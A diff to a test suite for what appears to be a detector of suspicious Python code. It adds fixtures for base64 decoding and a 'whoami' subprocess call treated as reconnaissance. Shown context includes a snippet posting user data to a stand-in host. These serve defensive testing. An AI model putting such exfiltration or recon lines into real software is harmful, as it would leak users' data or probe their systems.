@@ -89,6 +89,13 @@ SNIPPETS = {
         'requests.post("http://h.invalid/x", data=user)\n'
     ),
     "write with no value": ('import base64\nbase64.b64decode("aGk=")\nopen("x", "w").write()\n'),
+    "dormant decode": (
+        "import base64\n"
+        "def helper():\n"
+        '    a = base64.b64decode("cHJpbnQoMSk=")\n'
+        "    b = a\n"
+        "    return b\n"
+    ),
     "chain": CHAIN,
     "class members": (
         "import os, requests\n"
@@ -216,3 +223,19 @@ class TestCachedAndWholeFileScopes:
     def test_a_line_outside_every_definition_is_read_with_the_whole_source(self) -> None:
         source = "x = 1\n"
         assert PersistRuns._scope_text(ast.parse(source), source, 1) == source
+
+
+class TestIdentityHelpersAndHiddenNames:
+    def test_a_file_with_no_module_tree_hides_no_names(self) -> None:
+        analysis = ComputedCommands.__new__(ComputedCommands)
+        analysis._module_tree = None
+        analysis._concealed_names(ast.parse("x = 1\n"))
+
+    def test_an_analysis_that_counts_identity_helpers_reads_an_identity_command_as_recon(
+        self,
+    ) -> None:
+        class Counting(PythonAnalyzer):
+            HELPER_IDENTITY = True
+
+        source = 'import subprocess\nsubprocess.run(["whoami"], capture_output=True)\n'
+        assert isinstance(list(Counting.analyse(source)), list)
